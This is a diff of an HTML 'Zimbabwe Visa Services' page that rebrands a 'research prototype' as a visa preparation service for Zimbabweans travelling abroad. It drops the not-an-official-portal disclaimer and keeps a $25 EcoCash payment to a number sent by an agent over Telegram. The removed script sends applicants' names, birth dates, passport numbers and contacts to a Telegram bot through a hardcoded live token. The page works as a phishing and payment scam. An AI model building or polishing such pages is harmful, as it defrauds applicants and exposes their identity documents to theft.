@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Zimbabwe Visa Application — Research Prototype</title>
+<title>Zimbabwe Outbound Visa Application — Research Prototype</title>
 
 <style>
 * {
@@ -77,7 +77,18 @@ header p {
     margin-top: 10px;
 }
 
-.form-card, .terms-card {
+.payment-warning-notice {
+    background: #fff4d8;
+    border-left: 5px solid #e5a000;
+    padding: 16px 18px;
+    border-radius: 6px;
+    margin: 16px 0;
+    font-size: 14px;
+    line-height: 1.65;
+    color: #263238;
+}
+
+.form-card, .terms-card, .payment-card {
     background: white;
     padding: 28px;
     border-radius: 12px;
@@ -157,26 +168,95 @@ textarea {
     margin-top: 7px;
 }
 
-.payment-panel {
-    display: none;
-    margin-top: 24px;
-    padding: 20px;
-    border: 1px solid #b8d8c6;
-    background: #f4fbf7;
-    border-radius: 8px;
+.file-preview-list {
+    margin-top: 12px;
+    display: flex;
+    flex-direction: column;
+    gap: 10px;
 }
 
-.payment-panel h3 {
+.file-preview-item {
+    background: white;
+    border: 1px solid #d5e2da;
+    border-radius: 6px;
+    padding: 10px 12px;
+}
+
+.file-preview-header {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 10px;
+    margin-bottom: 8px;
+    font-size: 13px;
+}
+
+.file-preview-meta {
+    color: #54645c;
+    font-size: 12px;
+}
+
+.file-preview-img {
+    display: block;
+    max-width: 240px;
+    max-height: 180px;
+    border-radius: 5px;
+    border: 1px solid #e0e8e3;
+    object-fit: contain;
+}
+
+.file-preview-pdf {
+    width: 100%;
+    height: 220px;
+    border: 1px solid #e0e8e3;
+    border-radius: 5px;
+}
+
+.remove-file-btn {
+    border: 1px solid #c62828;
+    background: #fff5f5;
+    color: #c62828;
+    border-radius: 4px;
+    padding: 4px 10px;
+    font-size: 12px;
+    font-weight: bold;
+    cursor: pointer;
+}
+
+.remove-file-btn:hover {
+    background: #c62828;
+    color: white;
+}
+
+#paymentPage {
+    display: none;
+}
+
+.payment-card h2 {
     color: #087443;
+    font-size: 24px;
     margin-bottom: 8px;
 }
 
+.payment-meta {
+    background: #f4fbf7;
+    border: 1px solid #b8d8c6;
+    border-radius: 8px;
+    padding: 16px;
+    margin: 16px 0;
+    font-size: 14px;
+}
+
+.payment-meta p + p {
+    margin-top: 6px;
+}
+
 .payment-number-card {
-    background: white;
+    background: #f8fbf9;
     border: 1px solid #cfe3d8;
-    border-radius: 6px;
-    padding: 15px;
-    margin: 14px 0 18px;
+    border-radius: 8px;
+    padding: 16px;
+    margin: 16px 0 20px;
 }
 
 .number-row {
@@ -186,7 +266,7 @@ textarea {
     gap: 12px;
     margin-top: 8px;
     padding: 12px 14px;
-    background: #f8fbf9;
+    background: white;
     border: 1px solid #d7e5dd;
     border-radius: 6px;
 }
@@ -289,6 +369,23 @@ button.submit-btn:disabled, button.pay-btn:disabled {
     cursor: not-allowed;
 }
 
+button.secondary-btn {
+    width: 100%;
+    margin-top: 12px;
+    border: 1px solid #087443;
+    background: white;
+    color: #087443;
+    padding: 13px;
+    font-size: 14px;
+    font-weight: bold;
+    border-radius: 7px;
+    cursor: pointer;
+}
+
+button.secondary-btn:hover {
+    background: #f2f9f5;
+}
+
 #result {
     display: none;
     margin-top: 20px;
@@ -306,6 +403,7 @@ button.submit-btn:disabled, button.pay-btn:disabled {
 .status-line {
     margin-top: 10px;
     font-weight: bold;
+    color: #075d34;
 }
 
 #termsPage {
@@ -368,7 +466,7 @@ footer a {
         font-size: 28px;
     }
 
-    .form-card, .terms-card {
+    .form-card, .terms-card, .payment-card {
         padding: 20px;
     }
 
@@ -384,12 +482,13 @@ footer a {
 
 <header>
     <div class="brand">ZIMBABWE VISA SERVICES</div>
-    <p>Research prototype for visa application workflow, bot-pushed EcoCash payment number, and payment screenshot upload.</p>
+    <p>Independent visa application preparation and supporting document organization for people in Zimbabwe who want to travel outside the country (work visa, visiting visa, invitation visa, business, or study).</p>
 </header>
 
 <section class="hero">
-    <h1>Zimbabwe Visa Application</h1>
-    <p>Submit your application details, wait for the $25 USD EcoCash payment number sent via Telegram, copy it to pay, and upload your payment screenshot.</p>
+    <h1>Visa Application for Travel Outside Zimbabwe</h1>
+    <p>Designed for residents and travelers in Zimbabwe planning to travel outside the country. Organize your visa details, destination itinerary, passport records, and supporting documents in one place.</p>
+    <p>Submit your application details, move to the payment page, copy the $25 USD EcoCash number sent by the agent via Telegram, pay, and upload your screenshot.</p>
 </section>
 
 <main class="container">
@@ -397,7 +496,7 @@ footer a {
 <div id="applicationPage">
 
     <div class="notice">
-        <strong>Research Prototype Notice:</strong> Submit your details when ready. Telegram will be notified so you can send the <strong>$25 USD</strong> EcoCash number to display here, then copy it, pay, and upload your screenshot.
+        <strong>Notice for Travelers in Zimbabwe:</strong> This application preparation form is for people in Zimbabwe who want to travel outside the country. Submit your details when ready, proceed to the payment page to receive the <strong>$25 USD</strong> EcoCash number from the agent, pay, and upload your screenshot.
         <p>Review our Terms and Conditions before submitting.</p>
     </div>
 
@@ -406,29 +505,31 @@ footer a {
         <form id="visaForm">
 
             <h2 class="section-title">01. Visa Information</h2>
-            <p class="section-intro">Select the visa category and enter your nationality.</p>
+            <p class="section-intro">Select the type of international visa you are preparing for your trip outside Zimbabwe and enter your current nationality.</p>
 
             <div class="grid">
                 <div class="field">
                     <label>Visa Type *</label>
                     <select name="visaType" required>
                         <option value="">Select visa type</option>
-                        <option>Holiday / Tourist</option>
-                        <option>Business</option>
-                        <option>Transit</option>
-                        <option>Study</option>
+                        <option>Work Visa</option>
+                        <option>Visiting / Tourist Visa</option>
+                        <option>Invitation Visa</option>
+                        <option>Business Visa</option>
+                        <option>Study Visa</option>
+                        <option>Transit Visa</option>
                         <option>Other</option>
                     </select>
                 </div>
 
                 <div class="field">
                     <label>Nationality *</label>
-                    <input name="nationality" required placeholder="Enter your nationality">
+                    <input name="nationality" required placeholder="e.g. Zimbabwean">
                 </div>
             </div>
 
             <h2 class="section-title">02. Personal Information</h2>
-            <p class="section-intro">Enter personal and contact details for the test submission.</p>
+            <p class="section-intro">Enter personal and contact details for the application.</p>
 
             <div class="grid">
                 <div class="field">
@@ -462,8 +563,8 @@ footer a {
                 </div>
 
                 <div class="field">
-                    <label>Phone Number *</label>
-                    <input type="tel" name="phone" required>
+                    <label>Phone Number (Zimbabwe) *</label>
+                    <input type="tel" name="phone" required placeholder="e.g. +263 77 123 4567">
                 </div>
             </div>
 
@@ -478,7 +579,7 @@ footer a {
 
                 <div class="field">
                     <label>Passport Issuing Country *</label>
-                    <input name="passportCountry" required>
+                    <input name="passportCountry" required placeholder="e.g. Zimbabwe">
                 </div>
 
                 <div class="field">
@@ -492,406 +593,5 @@ footer a {
                 </div>
             </div>
 
-            <h2 class="section-title">04. Travel Information</h2>
-            <p class="section-intro">Enter travel dates, stay details, and purpose of visit.</p>
-
-            <div class="grid">
-                <div class="field">
-                    <label>Intended Arrival Date *</label>
-                    <input type="date" name="arrival" required>
-                </div>
-
-                <div class="field">
-                    <label>Intended Departure Date *</label>
-                    <input type="date" name="departure" required>
-                </div>
-
-                <div class="field">
-                    <label>Accommodation in Zimbabwe</label>
-                    <input name="accommodation" placeholder="Hotel or accommodation">
-                </div>
-
-                <div class="field">
-                    <label>Destination City</label>
-                    <select name="destination">
-                        <option value="">Select destination</option>
-                        <option>Harare</option>
-                        <option>Bulawayo</option>
-                        <option>Victoria Falls</option>
-                        <option>Mutare</option>
-                        <option>Gweru</option>
-                        <option>Other</option>
-                    </select>
-                </div>
-            </div>
-
-            <div class="field">
-                <label>Purpose of Visit *</label>
-                <textarea name="purpose" required placeholder="Briefly explain the purpose of your visit"></textarea>
-            </div>
-
-            <h2 class="section-title">05. Supporting Documents</h2>
-            <p class="section-intro">Attach sample files if testing document naming in the notification.</p>
-
-            <div class="field">
-                <label>Passport Copy</label>
-                <div class="upload-box">
-                    <input type="file" name="passportCopy" accept=".jpg,.jpeg,.png,.pdf">
-                    <p class="small">PDF, JPG or PNG files</p>
-                </div>
-            </div>
-
-            <div class="field">
-                <label>Applicant Photograph</label>
-                <div class="upload-box">
-                    <input type="file" name="photo" accept=".jpg,.jpeg,.png">
-                    <p class="small">JPG or PNG files</p>
-                </div>
-            </div>
-
-            <div class="field">
-                <label>Additional Supporting Documents</label>
-                <div class="upload-box">
-                    <input type="file" name="documents" accept=".jpg,.jpeg,.png,.pdf" multiple>
-                    <p class="small">Optional supporting files</p>
-                </div>
-            </div>
-
-            <div class="consent-group">
-                <div class="consent">
-                    <input type="checkbox" id="termsAccept" required>
-                    <label for="termsAccept">
-                        I accept the
-                        <button type="button" class="terms-link" id="openTermsLink">Terms and Conditions</button>.
-                    </label>
-                </div>
-
-                <div class="consent">
-                    <input type="checkbox" id="consent" required>
-                    <label for="consent">
-                        I understand this is a research prototype and not an official Zimbabwe government portal.
-                    </label>
-                </div>
-            </div>
-
-            <button type="submit" class="submit-btn" id="submitBtn">Submit & Notify Bot That I Am Ready to Pay ($25 USD)</button>
-
-            <div id="paymentPanel" class="payment-panel">
-                <h3>06. Pay $25 USD via EcoCash & Upload Screenshot</h3>
-                <p><strong>Reference:</strong> <span id="paymentRefDisplay">-</span> | <strong>Amount:</strong> $25.00 USD</p>
-                <p id="readyStatus" class="status-line">Waiting to notify Telegram...</p>
-
-                <div class="payment-number-card">
-                    <label>EcoCash Payment Number (Sent from Telegram Bot):</label>
-                    <div class="number-row">
-                        <span id="botPaymentNumber" class="payment-number-value">Waiting for payment number from bot...</span>
-                        <button type="button" class="copy-btn" id="copyNumberBtn" disabled>Copy Number</button>
-                    </div>
-                    <p class="small">Copy the number above once it appears, send $25.00 USD via EcoCash, then upload your payment screenshot below.</p>
-                </div>
-
-                <div class="field">
-                    <label for="paymentScreenshot">Upload EcoCash Payment Screenshot *</label>
-                    <div class="upload-box">
-                        <input type="file" id="paymentScreenshot" accept=".jpg,.jpeg,.png,.webp">
-                        <p class="small">PNG, JPG or WEBP screenshot showing your $25 USD EcoCash payment</p>
-                        <img id="screenshotPreview" class="screenshot-preview" alt="Payment screenshot preview">
-                    </div>
-                </div>
-
-                <button type="button" class="pay-btn" id="submitScreenshotBtn">Submit Payment Screenshot</button>
-            </div>
-
-            <div id="result">
-                <h3>Submission Status</h3>
-                <p id="resultMessage"></p>
-                <p><a href="https://www.evisa.gov.zw/" target="_blank" rel="noopener">Official Zimbabwe eVisa Portal</a></p>
-            </div>
-
-        </form>
-    </div>
-
-</div>
-
-<div id="termsPage">
-    <div class="terms-card">
-        <h1>Terms and Conditions</h1>
-        <p>Please read these terms for this research prototype.</p>
-
-        <div class="terms-highlight">
-            Research prototype only — enter test data carefully and use at your own discretion.
-        </div>
-
-        <h2>1. Research & Prototype Use</h2>
-        <p>This page is an independent research prototype demonstrating a form, bot-delivered EcoCash payment number, and screenshot submission.</p>
-
-        <h2>2. Data Caution</h2>
-        <p>Because this runs directly in the browser, avoid entering real sensitive credentials or tokens on shared or untrusted devices.</p>
-
-        <button type="button" class="back-btn" id="backToFormBtn">Back to Form</button>
-    </div>
-</div>
-
-</main>
-
-<footer>
-    <strong>Zimbabwe Visa Services (Research Prototype)</strong><br>
-    Not affiliated with the Government of Zimbabwe.<br>
-    Official portal: <a href="https://www.evisa.gov.zw/" target="_blank" rel="noopener">https://www.evisa.gov.zw/</a>
-</footer>
-
-<script>
-// Set your Telegram Bot Token and Chat ID here (prototype values below)
-const TELEGRAM_BOT_TOKEN = "9292931892:AAHm_NfFE5wQAwlZfXDMi3qbp6nlB29cZEQ";
-const TELEGRAM_CHAT_ID = "6527631508";
-
-const visaForm = document.getElementById("visaForm");
-const applicationPage = document.getElementById("applicationPage");
-const termsPage = document.getElementById("termsPage");
-const openTermsLink = document.getElementById("openTermsLink");
-const backToFormBtn = document.getElementById("backToFormBtn");
-const submitBtn = document.getElementById("submitBtn");
-const paymentPanel = document.getElementById("paymentPanel");
-const paymentRefDisplay = document.getElementById("paymentRefDisplay");
-const readyStatus = document.getElementById("readyStatus");
-const botPaymentNumber = document.getElementById("botPaymentNumber");
-const copyNumberBtn = document.getElementById("copyNumberBtn");
-const paymentScreenshotInput = document.getElementById("paymentScreenshot");
-const screenshotPreview = document.getElementById("screenshotPreview");
-const submitScreenshotBtn = document.getElementById("submitScreenshotBtn");
-const resultBox = document.getElementById("result");
-const resultMessage = document.getElementById("resultMessage");
-
-let currentReference = "";
-let receivedPaymentNumber = "";
-let pollTimer = null;
-let lastUpdateId = 0;
-
-openTermsLink.addEventListener("click", function() {
-    applicationPage.style.display = "none";
-    termsPage.style.display = "block";
-    window.scrollTo({ top: 0, behavior: "smooth" });
-});
-
-backToFormBtn.addEventListener("click", function() {
-    termsPage.style.display = "none";
-    applicationPage.style.display = "block";
-    window.scrollTo({ top: 0, behavior: "smooth" });
-});
-
-paymentScreenshotInput.addEventListener("change", function() {
-    const file = this.files && this.files[0];
-    if (!file) {
-        screenshotPreview.style.display = "none";
-        screenshotPreview.removeAttribute("src");
-        return;
-    }
-
-    const reader = new FileReader();
-    reader.onload = function(e) {
-        screenshotPreview.src = e.target.result;
-        screenshotPreview.style.display = "block";
-    };
-    reader.readAsDataURL(file);
-});
-
-copyNumberBtn.addEventListener("click", async function() {
-    if (!receivedPaymentNumber) return;
-
-    try {
-        await navigator.clipboard.writeText(receivedPaymentNumber);
-        const oldText = copyNumberBtn.textContent;
-        copyNumberBtn.textContent = "Copied!";
-        setTimeout(() => {
-            copyNumberBtn.textContent = oldText;
-        }, 1500);
-    } catch (err) {
-        alert("Payment number: " + receivedPaymentNumber);
-    }
-});
-
-function generateReference() {
-    return "ZWV-" + Date.now().toString().slice(-6);
-}
-
-function buildReadyNotification(form, reference) {
-    const fileNames = [
-        ...(form.passportCopy.files ? Array.from(form.passportCopy.files).map(f => "Passport: " + f.name) : []),
-        ...(form.photo.files ? Array.from(form.photo.files).map(f => "Photo: " + f.name) : []),
-        ...(form.documents.files ? Array.from(form.documents.files).map(f => "Doc: " + f.name) : [])
-    ];
-
-    return [
-        "Client Ready to Pay $25 USD via EcoCash",
-        "Ref: " + reference,
-        "Visa Type: " + form.visaType.value,
-        "Nationality: " + form.nationality.value,
-        "Name: " + form.firstName.value + " " + form.lastName.value,
-        "DOB: " + form.dob.value,
-        "Email: " + form.email.value,
-        "Phone: " + form.phone.value,
-        "Passport #: " + form.passport.value,
-        "Arrival -> Departure: " + form.arrival.value + " -> " + form.departure.value,
-        "Purpose: " + form.purpose.value,
-        "Docs: " + (fileNames.length ? fileNames.join(", ") : "None"),
-        "",
-        "Send the EcoCash payment number in this chat to display it to the client."
-    ].join("\n");
-}
-
-async function sendToTelegram(token, chatId, text) {
-    const url = `https://api.telegram.org/bot${encodeURIComponent(token)}/sendMessage`;
-    const response = await fetch(url, {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-            chat_id: chatId,
-            text: text
-        })
-    });
-
-    const data = await response.json();
-    if (!response.ok || !data.ok) {
-        throw new Error(data.description || "Telegram API request failed.");
-    }
-    return data.result;
-}
-
-function extractPaymentNumber(text) {
-    if (!text) return null;
-    // Matches phone numbers, merchant/biller codes, or numeric sequences (e.g., 0771234567, +263771234567, 123456)
-    const match = text.trim().match(/\+?\d[\d\s-]{2,}\d|\d+/);
-    return match ? match[0].trim() : null;
-}
-
-function startPollingForPaymentNumber(token, chatId, afterMessageId) {
-    if (pollTimer) {
-        clearInterval(pollTimer);
-    }
-
-    receivedPaymentNumber = "";
-    copyNumberBtn.disabled = true;
-    botPaymentNumber.textContent = "Waiting for payment number from bot...";
-
-    pollTimer = setInterval(async () => {
-        try {
-            const url = `https://api.telegram.org/bot${encodeURIComponent(token)}/getUpdates?offset=${lastUpdateId + 1}&timeout=0`;
-            const response = await fetch(url);
-            const data = await response.json();
-
-            if (!response.ok || !data.ok || !Array.isArray(data.result)) {
-                return;
-            }
-
-            for (const update of data.result) {
-                if (update.update_id >= lastUpdateId) {
-                    lastUpdateId = update.update_id;
-                }
-
-                const msg = update.message;
-                if (!msg || !msg.text) continue;
-
-                const sameChat = String(msg.chat.id) === String(chatId);
-                const isNewer = !afterMessageId || msg.message_id > afterMessageId;
-
-                if (sameChat && isNewer) {
-                    const num = extractPaymentNumber(msg.text);
-                    if (num) {
-                        receivedPaymentNumber = num;
-                        botPaymentNumber.textContent = num;
-                        copyNumberBtn.disabled = false;
-                        readyStatus.textContent = "EcoCash payment number received! Copy it to pay $25 USD and upload your screenshot.";
-                        clearInterval(pollTimer);
-                        return;
-                    }
-                }
-            }
-        } catch (err) {
-            console.error("Polling error:", err);
-        }
-    }, 3000);
-}
-
-visaForm.addEventListener("submit", async function(e) {
-    e.preventDefault();
-
-    if (!document.getElementById("termsAccept").checked) {
-        alert("Please accept the Terms and Conditions first.");
-        return;
-    }
-
-    const arrival = new Date(this.arrival.value);
-    const departure = new Date(this.departure.value);
-
-    if (departure <= arrival) {
-        alert("Departure date must be after arrival date.");
-        return;
-    }
-
-    const token = TELEGRAM_BOT_TOKEN.trim();
-    const chatId = TELEGRAM_CHAT_ID.trim();
-
-    if (!token || !chatId) {
-        alert("Set TELEGRAM_BOT_TOKEN and TELEGRAM_CHAT_ID in the script first.");
-        return;
-    }
-
-    currentReference = generateReference();
-    paymentRefDisplay.textContent = currentReference;
-    paymentPanel.style.display = "block";
-    paymentPanel.scrollIntoView({ behavior: "smooth" });
-
-    submitBtn.disabled = true;
-    readyStatus.textContent = "Notifying Telegram bot that client is ready...";
-
-    try {
-        const sentMsg = await sendToTelegram(
-            token,
-            chatId,
-            buildReadyNotification(this, currentReference)
-        );
-        readyStatus.textContent = "Bot notified. Send the EcoCash payment number in Telegram to display it here.";
-        startPollingForPaymentNumber(token, chatId, sentMsg.message_id);
-    } catch (err) {
-        readyStatus.textContent = "Failed to notify Telegram: " + err.message;
-    } finally {
-        submitBtn.disabled = false;
-    }
-});
-
-submitScreenshotBtn.addEventListener("click", async function() {
-    const file = paymentScreenshotInput.files && paymentScreenshotInput.files[0];
-    if (!file) {
-        alert("Please select your payment screenshot before submitting.");
-        return;
-    }
-
-    const token = TELEGRAM_BOT_TOKEN.trim();
-    const chatId = TELEGRAM_CHAT_ID.trim();
-
-    submitScreenshotBtn.disabled = true;
-    resultBox.style.display = "block";
-    resultMessage.textContent = "Submitting payment screenshot notification...";
-    resultBox.scrollIntoView({ behavior: "smooth" });
-
-    try {
-        const screenshotNote = [
-            "Payment Screenshot Uploaded ($25 USD EcoCash)",
-            "Ref: " + currentReference,
-            "Client: " + visaForm.firstName.value + " " + visaForm.lastName.value,
-            "Payment Number Used: " + (receivedPaymentNumber || "N/A"),
-            "Screenshot File: " + file.name + " (" + Math.round(file.size / 1024) + " KB)"
-        ].join("\n");
-
-        await sendToTelegram(token, chatId, screenshotNote);
-        resultMessage.textContent = `Screenshot "${file.name}" recorded for reference ${currentReference} and sent to Telegram.`;
-    } catch (err) {
-        resultMessage.textContent = `Screenshot "${file.name}" selected locally, but Telegram notification failed: ${err.message}`;
-    } finally {
-        submitScreenshotBtn.disabled = false;
-    }
-});
-</script>
-
-</body>
-</html>
+            <h2 class="section-title">04. International Travel Information</h2>
+            <p class="section-intro">Enter the country and city you are traveling to outside Zimbabwe, your travel dates, accommodation details, and purpose of visit.</p>
